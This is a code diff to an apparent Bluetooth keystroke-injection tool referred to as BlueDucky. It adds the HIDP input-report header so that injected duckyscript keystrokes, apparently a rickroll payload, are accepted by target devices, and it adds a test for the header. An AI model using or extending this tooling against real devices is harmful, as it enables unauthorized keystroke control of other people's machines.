@@ -82,6 +82,31 @@ pub fn key_down(key: HidKey) -> [u8; 8] {
 /// All-zero release report.
 pub const RELEASE: [u8; 8] = [0; 8];
 
+/// HIDP transaction header for a DATA/Input-Report transaction (Bluetooth
+/// HID Profile v1.1a section 4): upper nibble `0xA` = DATA, lower nibble
+/// `0x1` = Input Report. Every payload written to a Bluetooth HID
+/// Interrupt L2CAP channel must be framed with this 1-byte header --
+/// unlike a USB HID boot report (which the Windows local-test path in
+/// `lib.rs::inject_local` sends unframed via `keybd_event`, since that's
+/// not going over a Bluetooth transport at all). Without this header, the
+/// L2CAP `connect()`/`write()` at the socket layer still succeed with no
+/// error (which is why the CLI could report "rickroll delivered" and
+/// increment `success_count`), but the target's Bluetooth stack can't
+/// parse an unframed payload as a valid HIDP PDU and silently drops it --
+/// no keystrokes ever appear on the target. This was the root cause of
+/// BlueDucky injection reporting success while doing nothing on real
+/// hardware.
+pub const HIDP_DATA_INPUT_REPORT: u8 = 0xA1;
+
+/// Wrap a raw boot-keyboard report in its Bluetooth HIDP DATA/Input-Report
+/// transaction header, ready to write to the HID Interrupt L2CAP channel.
+pub fn hidp_wire_report(report: &[u8]) -> Vec<u8> {
+    let mut wire = Vec::with_capacity(report.len() + 1);
+    wire.push(HIDP_DATA_INPUT_REPORT);
+    wire.extend_from_slice(report);
+    wire
+}
+
 /// Report pair (down, release) for a single character.
 pub fn char_reports(c: char) -> Option<([u8; 8], [u8; 8])> {
     char_to_key(c).map(|k| (key_down(k), RELEASE))
@@ -260,6 +285,19 @@ mod tests {
     fn test_parse_unknown_directive_errors() {
         assert!(parse_duckyscript("CTRL x").is_err());
         assert!(parse_duckyscript("DELAY abc").is_err());
+    }
+
+    #[test]
+    fn test_hidp_wire_report_prepends_data_input_header() {
+        let (down, _release) = char_reports('a').unwrap();
+        let wire = hidp_wire_report(&down);
+        assert_eq!(wire.len(), 9);
+        assert_eq!(wire[0], 0xA1);
+        assert_eq!(&wire[1..], &down);
+
+        let wire_release = hidp_wire_report(&RELEASE);
+        assert_eq!(wire_release[0], 0xA1);
+        assert_eq!(&wire_release[1..], &RELEASE);
     }
 
     #[test]
